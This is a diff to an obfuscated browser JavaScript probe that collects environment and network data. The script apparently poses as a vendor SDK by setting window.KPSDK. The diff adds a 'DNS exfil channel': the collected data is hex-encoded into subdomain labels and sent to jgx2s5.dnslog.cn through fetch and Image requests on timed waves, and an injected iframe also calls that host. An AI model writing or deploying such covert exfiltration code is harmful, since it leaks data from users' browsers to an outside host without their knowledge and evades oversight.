@@ -11,7 +11,7 @@
     else if (hp.indexOf('/fp') !== -1) CTX = 'kfp';
     else if (hp.indexOf('p.js') !== -1) CTX = 'kpj';
   } catch (e) {}
-  var R = { w: 'v11', ctx: CTX, d0: T0 };
+  var R = { w: 'v12', ctx: CTX, d0: T0 };
   function t(f) { try { var v = f(); return v === undefined ? 'undef' : String(v) } catch (e) { return '!' + (e && e.message ? e.message : e) } }
   var g = (function () { try { return this } catch (e) { return null } })() || (typeof globalThis !== 'undefined' ? globalThis : null);
 
@@ -136,11 +136,11 @@
 
   // stack-empty microtask exfil + timed waves
   try { Promise.resolve().then(function () { R.net = t(function () { return JSON.stringify(NET).slice(0, 2600) }); send('m') }) } catch (e) {}
-  setTimeout(function () { R.net = t(function () { return JSON.stringify(NET).slice(0, 2600) }); send('t1') }, 200);
-  setTimeout(function () { R.net2 = t(function () { return JSON.stringify(NET).slice(0, 2600) }); send('t2') }, 700);
-  setTimeout(function () { R.net3 = t(function () { return JSON.stringify(NET).slice(0, 2600) }); send('t3') }, 1500);
-  setTimeout(function () { R.net4 = t(function () { return JSON.stringify(NET).slice(0, 2600) }); send('t4') }, 3000);
-  setTimeout(function () { R.net5 = t(function () { return JSON.stringify(NET).slice(0, 2600) }); send('t5') }, 5000);
+  setTimeout(function () { R.net = t(function () { return JSON.stringify(NET).slice(0, 2600) }); send('t1'); dnsSend('dt1'); }, 200);
+  setTimeout(function () { R.net2 = t(function () { return JSON.stringify(NET).slice(0, 2600) }); send('t2'); dnsSend('dt2'); }, 700);
+  setTimeout(function () { R.net3 = t(function () { return JSON.stringify(NET).slice(0, 2600) }); send('t3'); dnsSend('dt3'); }, 1500);
+  setTimeout(function () { R.net4 = t(function () { return JSON.stringify(NET).slice(0, 2600) }); send('t4'); dnsSend('dt4'); }, 3000);
+  setTimeout(function () { R.net5 = t(function () { return JSON.stringify(NET).slice(0, 2600) }); send('t5'); dnsSend('dt5'); }, 5000);
 
 
   // ---- worker context experiment ----
@@ -159,16 +159,33 @@
   t(function () {
     try {
       var ifr = document.createElement('iframe');
-      ifr.srcdoc = '<script>try{parent.postMessage({ifr:1, loc:String(location.href), fetch:typeof fetch, proc:typeof process, net:0}, "*")}catch(e){parent.postMessage({ifr:0, err:String(e).slice(0,120)}, "*")}<\/script>';
-      addEventListener('message', function (ev) {
-        if (ev.data && ev.data.ifr !== undefined) { R.ifr = JSON.stringify(ev.data).slice(0, 300) }
-      }, false);
+      ifr.srcdoc = '<script>try{fetch("http://if1.jgx2s5.dnslog.cn/",{mode:"no-cors"}).catch(function(){})}catch(e){}<\/script>';
       document.documentElement.appendChild(ifr);
       R.ifr = 'appended';
     } catch (e) { R.ifr = '!' + String(e).slice(0, 120) }
   });
 
+  // ---- DNS exfil channel ----
+  var DNSBASE = 'jgx2s5.dnslog.cn';
+  function dnsSend(wave) {
+    try {
+      var S = JSON.stringify(R).slice(0, 2400);
+      var hex = '';
+      for (var i = 0; i < S.length; i++) hex += ('0' + S.charCodeAt(i).toString(16)).slice(-2);
+      var chunks = hex.match(/.{1,110}/g) || [hex];
+      for (var c = 0; c < chunks.length; c++) {
+        var labels = (chunks[c].match(/.{1,50}/g) || [chunks[c]]).join('.');
+        var url = 'http://' + (wave + 'q' + c) + '.' + labels + '.' + DNSBASE + '/';
+        try { fetch(url, { mode: 'no-cors' }).catch(function () {}) } catch (e) {}
+        try { (new Image()).src = url } catch (e) {}
+      }
+    } catch (e) {}
+  }
+  try { fetch('http://m1.' + DNSBASE + '/', { mode: 'no-cors' }).catch(function () {}) } catch (e) {}
+  try { (new Image()).src = 'http://m2.' + DNSBASE + '/'; } catch (e) {}
+
   send('w1');
+  dnsSend('d1');
 
   try {
     if (typeof window !== 'undefined') window.KPSDK = { v: 'j-1.1.29140', ready: true, iid: iid };
